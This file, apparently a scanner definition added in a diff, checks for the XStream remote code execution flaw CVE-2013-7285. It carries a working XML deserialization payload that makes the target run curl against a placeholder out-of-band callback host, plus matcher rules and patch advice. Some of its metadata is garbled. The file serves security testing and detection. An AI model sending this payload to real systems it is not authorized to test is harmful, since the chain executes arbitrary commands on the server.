@@ -1,0 +1,86 @@
+Id:
+VulnIde: 'vuln-Tss-16341'
+Name: 'XStream <1.4.6/1.4.10 - Remote Code Execution'
+CVEId: 'CVE-2013-7285'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/'
+    Headers: |-
+      Content-Type: application/xml
+    PostData: |-
+      <sorted-set>
+          <string>foo</string>
+          <contact class='dynamic-proxy'>
+            <interface>java.lang.Comparable</interface>
+            <handler class='java.beans.EventHandler'>
+                <target class='java.lang.ProcessBuilder'>
+                    <command>
+                      <string>curl</string>
+                      <string>http://{{interactsh-url}}</string>
+                    </command>
+                </target>
+                <action>start</action>
+            </handler>
+        </contact>
+      </sorted-set>
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: all
+    Condition: contains_any
+    Content: |-
+      http
+  - MatchType: text
+    ResponseIndex: -1
+    Target: all
+    Condition: contains_any
+    Content: |-
+      User-Agent: curl
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】XStream <1.4.6/1.4.10 - Remote Code Execution
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-29168），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：c,v,e,,,c,v,e,2
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-29168）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=129168
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: XStream <1.4.6/1.4.10 - Remote Code Execution
+    Description: |
+      【语料描述】XStream <1.4.6/1.4.10 - Remote Code Execution
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-29168），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：c,v,e,,,c,v,e,2
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-29168）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: XStream <1.4.6/1.4.10 - Remote Code Execution
+    Description: |
+      [Corpus] XStream <1.4.6/1.4.10 - Remote Code Execution (xsssql aid-29168). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 2 matcher rule(s). Tags: c,v,e,,,c,v,e,2.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
